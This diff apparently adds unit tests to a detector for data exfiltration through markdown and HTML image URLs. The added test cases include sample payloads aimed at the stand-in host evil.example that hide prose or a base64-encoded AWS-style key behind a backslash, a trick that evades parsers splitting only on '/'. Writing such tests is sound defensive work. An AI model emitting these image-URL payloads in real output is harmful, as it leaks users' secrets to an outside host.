@@ -1237,3 +1237,70 @@ def test_a_run_together_slug_behind_asia_is_read_as_a_key_id_and_that_is_named(n
     assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [
         "MARKDOWN_IMAGE_EXFIL"
     ]
+
+
+# ==========================================================================
+# Second review round: the URL the browser requests, `%2B`, and splits.
+# ==========================================================================
+
+_PERCENT_PROSE = PROSE.replace(" ", "%20")
+_KEY_BASE64 = base64.b64encode(b"AKIAIOSFODNN7EXAMPLE").decode()
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        f"![x](https://evil.example\\{_PERCENT_PROSE}.png)",
+        f"![x](https://evil.example\\{_KEY_BASE64})",
+        f'<img src="https://evil.example\\{_PERCENT_PROSE}.png">',
+        f'<img src="https://evil.example\\{_KEY_BASE64}">',
+        f"![x](https://evil.example/img\\{_KEY_BASE64}.png)",
+    ],
+    ids=[
+        "prose-behind-a-backslash",
+        "key-behind-a-backslash",
+        "prose-behind-a-backslash-in-html",
+        "key-behind-a-backslash-in-html",
+        "key-in-a-segment-a-backslash-opens",
+    ],
+)
+def test_a_backslash_ends_the_authority_and_a_segment_as_it_does_in_a_browser(
+    content: str,
+) -> None:
+    """For http and https a browser reads `\\` in the authority and the path as `/`.
+
+    So `https://evil.example\\<payload>` requests `/<payload>` from
+    `evil.example`. The authority used to end at `/` or `?` only, the whole
+    payload became one host label, and a label is never held to the prose test:
+    each of these was allowed where the same URL written with `/` was denied.
+
+    Mutations watched. `\\\\` taken out of `_AUTHORITY_END`: the first four
+    FAIL. The path split on `/` alone: the last FAILS.
+    """
+    assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [
+        "MARKDOWN_IMAGE_EXFIL"
+    ]
+
+
+def test_a_backslash_splits_the_authority_and_the_path_and_never_the_query() -> None:
+    """The query is where a backslash is a literal, and a Windows path is a value.
+
+    Mutation watched: the query split at `\\\\` as well. FAILS on the values.
+    """
+    pieces = url_exfiltration._url_pieces("https://h.example\\a\\b.png?p=C:\\x\\y&q=\\frac#f\\g")
+    assert pieces.labels == ["h", "example"]
+    assert pieces.segments == ["a", "b.png"]
+    assert pieces.values == ["C:\\x\\y", "\\frac"]
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        "![r](https://cdn.example.com/render.png?path=C:\\Users\\Public\\Pictures\\cat.jpg)",
+        '<img src="https://math.example.com/tex.png?f=\\frac{1}{2}\\sqrt{x}" alt="formula">',
+        "![l](https://cdn.example.com\\images\\2024\\logo.png)",
+    ],
+    ids=["windows-path-in-a-value", "escaped-backslash-in-a-value", "backslash-path"],
+)
+def test_an_ordinary_backslash_stays_allowed(content: str) -> None:
+    assert build("url-exfiltration").check(content, OUT).decision == "allow"
